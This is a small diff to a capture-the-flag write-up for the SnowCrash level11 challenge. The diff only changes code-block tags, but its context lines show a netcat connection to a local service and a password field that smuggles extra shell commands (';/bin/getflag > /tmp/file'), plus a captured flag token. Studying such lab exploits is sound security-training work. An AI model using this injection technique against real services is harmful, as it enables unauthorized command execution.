@@ -1,6 +1,6 @@
 # Abstract
 
-```shell
+```console
 level11@SnowCrash:~$ nc 127.0.0.1 5151
 Password: ; /bin/getflag > /tmp/file ; ls
 Erf nope..
@@ -14,7 +14,7 @@ Check flag.Here is your token : fa6v5ateaw21peobuub8ipe6s
 
 ## Initial indications
 
-```shell
+```console
 level11@SnowCrash:~$ ls -l
 total 4
 -rwsr-sr-x 1 flag11 level11 668 Mar  5  2016 level11.lua
